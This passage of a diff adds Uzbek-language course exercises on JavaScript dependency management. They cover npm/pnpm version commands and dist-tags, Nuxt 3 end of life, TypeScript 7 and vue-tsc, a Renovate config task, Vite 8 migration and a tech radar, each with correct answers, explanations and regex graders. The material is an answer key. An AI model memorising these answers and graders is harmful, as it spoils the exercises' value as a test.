++ /^(pnpm|npm)\s+(list|ls|why)\s+(.*\s)?nuxt\b/ :: O‘rnatilgan paketlarni ko‘rsatadigan buyruq: `pnpm list <paket>`.
+! `package.json` faqat diapazonni aytadi (`^4.4.0`), o‘rnatilgani esa boshqa bo‘lishi mumkin.
+--- fill
+Loyihadagi hamma eskirgan paketlar ro‘yxati. :: pnpm …
+= pnpm outdated
+* /^(pnpm|npm)\s+outdated\b/ :: “Eskirgan” degan ma’nodagi buyruq bor.
+--- fill
+Reyestrdagi `latest`, `rc`, `beta` teglari. :: npm view …
+= npm view nuxt dist-tags
+* /^(npm|pnpm)\s+(view|info|show)\s+nuxt\b/ :: Reyestrdagi ma’lumot: `npm view nuxt …`.
+* /dist-tags/ :: Teglar maydonining nomini ham yozing.
+
+=== 12.2
+mode: quiz
+--- intro
+`npm view vue dist-tags` shuni ko‘rsatdi: `latest: 3.5.46`, `rc: 3.6.0-rc.17`.
+--- pick
+`pnpm add vue` qaysi versiyani o‘rnatadi?
++ `3.5.46` :: Teg yozilmasa, `latest` olinadi.
+- `3.6.0-rc.17` :: Raqami katta, lekin u `rc` tegida. O‘zi hech qachon tanlanmaydi.
+- Qaysi biri oxirgi chiqqan bo‘lsa, o‘shani :: Sana emas, `latest` tegi hal qiladi.
+--- fill
+3.6 RC’ni sinov loyihasida qanday o‘rnatasiz? :: pnpm add …
+= pnpm add vue@rc
+* /^(pnpm|npm|yarn|bun)\s+(add|i|install)\s+(-\S+\s+)*vue@/ :: Paket nomidan keyin `@` bilan teg yoki versiya yoziladi.
+* /vue@(rc|3\.6\.0-rc\.\d+)\b/ :: Tegning nomi — `rc`.
+--- many
+Nega uni production’ga qo‘ymaysiz?
++ API hali o‘zgarishi mumkin
++ Kutubxona va vositalar unga moslashmagan bo‘lishi mumkin
++ Xatolar hali topilyapti
+- RC litsenziyasi tijoriy ishlatishni taqiqlaydi :: Litsenziya o‘sha-o‘sha.
+
+=== 12.3
+mode: quiz
+--- intro
+Sizga Nuxt 3.20 dagi loyiha topshirildi. Hozir — 2026-yil dekabr.
+--- pick
+Asosiy xavf nima?
++ Nuxt 3 ning qo‘llab-quvvatlashi 2026-07-31 da tugagan, 3.20 esa undan oldingi zaifliklarni ham tuzatmagan :: 2026-yil may va iyul advisory’lari faqat 3.21.x da yopilgan.
+- Nuxt 3 ilovalari ishlashdan to‘xtagan :: Ishlayveradi. Xavfi — yangi zaifliklar endi tuzatilmaydi.
+- npm Nuxt 3 ni o‘chirib tashlagan :: Paketlar joyida turadi.
+--- order
+Yangilash rejasini tartiblang.
+1. Darhol Nuxt 3 ning oxirgi patch’iga (3.21.x) o‘tish :: Eng tez va eng arzon himoya.
+2. `future.compatibilityVersion: 4` bilan yangi xatti-harakatni sinash
+3. Codemod va `app/` papka tuzilmasi
+4. Testlar va staging
+5. Nuxt 4 ga o‘tish
+
+=== 12.4
+mode: quiz
+--- intro
+Jamoadoshingiz `typescript` ni 7.0 ga yangiladi va `vue-tsc` ishlamay qoldi.
+--- pick
+Sababi nima?
++ `vue-tsc` TypeScript’ning dasturiy API’siga tayanadi, 7.0 da esa u hali yo‘q :: Go’da qayta yozilgan kompilyator avval buyruq sifatida chiqdi, barqaror API 7.1 ga rejalashtirilgan.
+- Vue TypeScript’ni qo‘llashni to‘xtatgan :: Aksincha, Vue’ning o‘zi ham TypeScript’da yozilgan.
+- `tsconfig.json` formati o‘zgargan :: Asosiy to‘siq bu emas: `.ts` fayllarda `tsc` ishlayapti.
+--- many
+Qaysi yechimlar to‘g‘ri?
++ `vue-tsc` uchun TypeScript 6 ni qoldirish, `.ts` fayllarga `tsc` 7.0 :: Rasmiy `@typescript/typescript6` paketi ikkalasini yonma-yon ishlatishga imkon beradi.
++ Butun loyihada 7.x API’si va Vue vositalari tayyor bo‘lguncha 6.0 da qolish :: Eng sodda yo‘l.
+- `vue-tsc` tekshiruvini CI’dan olib tashlash :: `.vue` fayllardagi tip xatolari production’ga o‘tib ketadi.
+- `// @ts-ignore` larni qo‘shib chiqish :: Muammo koddagi tiplarda emas, vositaning o‘zida.
+
+=== 12.5
+mode: quiz
+--- intro
+Advisory: “Nuxt 4.4.0–4.6.x, server islands yoqilgan bo‘lsa…”. Loyihangiz ta’sirlanganmi?
+--- order
+Qadamlarni tartiblang.
+1. O‘rnatilgan aniq versiyani ko‘rish: `pnpm why nuxt` yoki lockfile
+2. Shart bajarilganmi: `componentIslands` yoki `.server.vue` komponentlar bormi
+3. Ta’sirlangan yo‘llar production’da ochiqmi
+4. Tuzatilgan versiyaga yangilash va jurnalda hujum izlarini qidirish
+--- pick
+`package.json` da `"nuxt": "^4.4.0"` turibdi. Shu yetarli dalilmi?
++ Yo‘q: aniq versiyani lockfile aytadi :: `^4.4.0` ostida 4.4.2 ham, 4.7.1 ham o‘rnatilgan bo‘lishi mumkin.
+- Ha: 4.4.0 ro‘yxatda bor :: Bu diapazonning boshi, o‘rnatilgani esa boshqa bo‘lishi mumkin.
+- Ha: `^` eng yangisini beradi, demak xavfsiz :: Lockfile bo‘lsa, eski versiya qolaveradi.
+
+=== 12.6
+mode: code
+lang: json
+--- note
+Renovate sozlamasini yozing: hamma yangilanish kamida 3 kun kutsin; <code>patch</code> — avtomatik merge; <code>major</code> — avtomatik merge qilinmasin.
+--- starter
+{
+  "extends": ["config:recommended"]
+}
+--- solution
+{
+  "extends": ["config:recommended"],
+  "minimumReleaseAge": "3 days",
+  "packageRules": [
+    { "matchUpdateTypes": ["patch"], "automerge": true },
+    { "matchUpdateTypes": ["major"], "automerge": false, "dependencyDashboardApproval": true }
+  ]
+}
+--- tests
+const eff = type => Object.assign({ automerge: !!json.automerge, minimumReleaseAge: json.minimumReleaseAge }, ...(json.packageRules || []).filter(r => !r.matchUpdateTypes || r.matchUpdateTypes.includes(type)))
+test('tavsiya etilgan asos joyida', () => expect(json.extends).toContain('config:recommended'))
+test('patch: avtomatik merge', () => expect(eff('patch').automerge).toBe(true))
+test('patch: chiqqaniga 3 kun bo‘lgach', () => { if (!/^3 days?$/.test(eff('patch').minimumReleaseAge || '')) throw new Error('minimumReleaseAge: "3 days"') })
+test('major va minor: avtomatik merge yo‘q', () => { expect(eff('major').automerge).toBe(false); expect(eff('minor').automerge).toBe(false) })
+
+=== 12.7
+mode: quiz
+opts: `Map.prototype.getOrInsertComputed` | `Math.sumPrecise` | `Error.isError` | `Array.fromAsync`
+--- intro
+Loyiha boshqaruvi ilovasida qaysi yangi imkoniyat foyda beradi?
+--- pick
+Vazifalarni status bo‘yicha guruhlash: guruh yo‘q bo‘lsa yaratib, darhol unga qo‘shish.
+= `Map.prototype.getOrInsertComputed` :: `groups.getOrInsertComputed(t.status, () => []).push(t)`
+--- pick
+0.1 soatlik yozuvlar yig‘indisi `0.30000000000000004` chiqmasin.
+= `Math.sumPrecise` :: Suzuvchi nuqta xatolari to‘planib ketmaydi. Pul uchun baribir butun son ishlating.
+--- pick
+`catch` ga tushgan narsa haqiqiy xato obyektimi? U iframe’dan kelgan bo‘lishi ham mumkin.
+= `Error.isError` :: `instanceof Error` boshqa oynadan kelgan xatoda `false` beradi.
+--- pick
+Sahifalangan API’ni async iterator bilan aylanib, hammasini bitta massivga yig‘ish.
+= `Array.fromAsync` :: `await Array.fromAsync(allTasks())`
+
+=== 12.8
+mode: quiz
+--- intro
+Vite 6 dagi loyihani Vite 8 ga o‘tkazasiz.
+--- many
+Nimalarni tekshirish kerak?
++ Node versiyasi (20.19+ yoki 22.12+) :: Eskirog‘ida Vite ishga tushmaydi.
++ `rollupOptions`, `esbuild` sozlamalari va maxsus plaginlar :: Ichkarida endi Rolldown va Oxc ishlaydi: ko‘pi o‘zi o‘giriladi, maxsuslari esa yo‘q.
++ Vitest va `@vitejs/plugin-vue` versiyalari mosligi :: Eski plagin yangi Vite bilan o‘rnatilmasligi mumkin.
++ Build natijasi: hajm va chunk’lar soni :: Bundler almashdi, bo‘linish ham boshqacha bo‘lishi mumkin.
+- Hamma `.vue` fayllarni qayta yozish :: Komponentlar sintaksisi o‘zgarmaydi.
+- Bazani migratsiya qilish :: Vite faqat frontend yig‘uvchisi.
+--- pick
+Qaysi yo‘l xavfsizroq?
++ Alohida branch’da yangilab, build, testlar va preview’ni solishtirish :: Farqni production’dan oldin ko‘rasiz.
+- `main` da yangilab, shikoyat kutish :: Ba’zi xatolar faqat ma’lum sahifada chiqadi, ularni foydalanuvchi topadi.
+- `--force` bilan o‘rnatish :: Mos kelmagan bog‘liqliklar ogohlantirishini yashiradi, xolos.
+
+=== 12.9
+mode: quiz
+opts: Qo‘llaymiz | Sinaymiz | Kutamiz | To‘xtatamiz
+--- intro
+Jamoaning texnologik radari: oyiga bir marta har vositaga baho beriladi. 2026-yil dekabridagi holat bo‘yicha baholang.
+--- pick
+Nuxt 3 (EOL — 2026-07-31).
+= To‘xtatamiz :: Xavfsizlik tuzatishlari chiqmaydi: yangi ish boshlanmaydi, borlari ko‘chiriladi.
+~ Kutamiz :: Kutish xavfni kamaytirmaydi, u har oy oshib boradi.
+--- pick
+Vue 3.5 (`latest`).
+= Qo‘llaymiz :: Barqaror va hamma vosita qo‘llaydi.
+--- pick
+Vue 3.6 (`rc`).
+= Sinaymiz :: Alohida branch yoki tajriba loyihasida.
+~ Qo‘llaymiz :: RC’da API hali o‘zgarishi mumkin.
+--- pick
+`.vue` loyihada TypeScript 7.0 (Vue vositalari hali tayyor emas).
+= Kutamiz :: Rasmiy e’lonni kuzatamiz, shart aniq: Vue vositalari 7.x API’sini qo‘llasin.
+~ Qo‘llaymiz :: `.vue` fayllardagi tip tekshiruvi ishlamay qoladi.
+--- pick
+Radar qarorlari qayerda yoziladi?
++ ADR sifatida repo’da, `docs/adr/` da :: Sababi bilan. Yarim yildan keyin “nega?” degan savolga javob tayyor turadi.
+- Navbatchining shaxsiy eslatmasida :: U ta’tilga chiqsa, qaror ham yo‘qoladi.
+- Faqat yig‘ilishda og‘zaki :: Bir oydan keyin har kim boshqacha eslaydi.
+
+=== 12.10
+mode: quiz
+--- intro
+Blogda: “Vue 3.6 iyulda chiqdi”. Hozir — 2026-yil dekabr.
+--- fill
+Buni bitta buyruq bilan qanday tekshirasiz? :: npm …
+= npm view vue dist-tags
+* /^(npm|pnpm)\s+(view|info|show)\s+vue\b/ :: Reyestrdan so‘rang: `npm view vue …`.
+* /(dist-tags|version|time)/ :: Qaysi maydon `latest` ni ko‘rsatadi?
+--- pick
+Natija: `latest: 3.5.46`, `rc: 3.6.0-rc.17`. Xulosa?
++ Da’vo noto‘g‘ri: 3.6 hali RC :: Maqolalar beta yoki RC’ni ko‘pincha “reliz” deb yozadi.
+- Da’vo to‘g‘ri: 3.6 raqami bor :: `rc` — nomzod, `latest` esa hali 3.5.
+- Reyestr eskirgan :: Aksincha, reyestr — birlamchi manba, maqola esa ikkilamchi.
+--- many
+Yana qaysi manbalar birlamchi?
++ `github.com/vuejs/core/releases` :: Rasmiy relizlar ro‘yxati.
++ `blog.vuejs.org` :: Jamoaning o‘z e’lonlari.
+- Mashhur dasturchining posti :: Foydali bo‘lishi mumkin, lekin u ham birlamchi manbadan olgan.
+- AI yordamchisining javobi :: Uning bilimi ma’lum sanada to‘xtagan. Tekshirishda yordam berishi mumkin, lekin havola bilan.
